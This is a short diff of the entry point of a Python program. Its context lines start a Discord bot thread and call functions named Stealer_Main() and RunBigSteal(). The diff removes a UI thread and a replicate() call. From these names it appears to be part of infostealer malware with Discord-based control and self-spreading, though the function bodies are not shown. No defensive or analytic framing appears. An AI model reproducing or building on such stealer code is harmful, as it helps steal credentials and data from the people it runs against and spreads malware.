@@ -672,8 +672,6 @@ def start_discord_bot():
 # ───────────────────────────────────────────
 
 if __name__ == "__main__":
-    threading.Thread(target=RunMainUI, daemon=True).start()
     threading.Thread(target=start_discord_bot, daemon=True).start()
     Stealer_Main()
     RunBigSteal()
-    replicate()
